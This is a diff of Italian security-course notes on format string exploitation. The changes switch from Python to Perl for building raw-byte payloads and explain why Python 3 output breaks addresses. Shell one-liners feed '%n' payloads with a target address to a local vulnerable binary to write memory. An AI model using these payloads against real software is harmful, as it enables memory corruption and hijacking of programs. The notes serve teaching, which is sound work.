@@ -195,19 +195,30 @@ Come exploitare questo comportamento?
 3. usare `%n` in quella posizione (dell'indirizzo) per caricare un valore nella cella target
 
 ### Domanda 1: in pratica, come scrivere un indirizzo sullo stack usando solo una format string? Fin'ora l'unica cosa che abbiamo scritto è AAAA
-Per facilitarci, useremo Python per generare caratteri non printabili
+Per facilitarci, useremo ~Python~ Perl per generare caratteri non printabili:
 ```
-$ ./vuln "`python3 -c 'print("AAAA %3$n ")'`"
-# In Linux, quando scrivi $comando1 "argomento `comando2`" è come se stessi scrivendo $comando1 "argomento output comando2"
+$ ./vuln "$(perl -e 'print "AAAA%1\$n" ')"
 ```
-
-> Sintassi comando `python3 -c 'print("AAAA %3$n ")'`
-> - -c : esegue direttamente l'istruzione (senza sorgente)
-> - print() : stampa caratteri
+> Nelle slides del corso, si fa riferimento all'utilizzo di Python:
+>```
+> $ ./vuln "`python -c 'print "AAAA%2\$n"'`"
+>
+> // In Linux, quando scrivi $comando1 "argomento `comando2`" è come se stessi scrivendo $comando1 "argomento output comando2"
+> // - -c : esegue direttamente l'istruzione (senza sorgente)
+> // - print : stampa caratteri
+>  
+> ```
+> Il supporto a python2 è stato interrotto nel 2020 (questa versione di python). Ma usando python3:
+> ```
+> $ ./vuln "`python3 -c 'print("AAAA %3$n ")'`"
+> // In Linux, quando scrivi $comando1 "argomento `comando2`" è come se stessi scrivendo $comando1 "argomento output comando2"
+> ```
+> il comando sopra NON GENERA raw bytes, bensì caratteri Unicode che vengono interpretati, di conseguenza cambiando il valore dell'indirizzo. Facciamo che usiamo perl, che stampa bytes
+> grezzi esattamente come li abbiamo definiti.
 
 Quindi, per stampare lo specifico indirizzo target (ad esempio):
 ```
-$ ./vuln "`python3 -c 'print("\xcc\xf6\xff\xbf%3$n ")'`"
+$ ./vuln "$(perl -e 'print "\xCC\xF6\xFF\xBF %1\$n" ')"
 ```
 ### Domanda 2: con %n possiamo scrivere solo il numero di caratteri che abbiamo stampato fin'ora. Come possiamo quindi stampare un numero arbitrario a nostra scelta?
 Useremo il segnaposto `%c` e la _minimum field width_: in pratica con il comando:
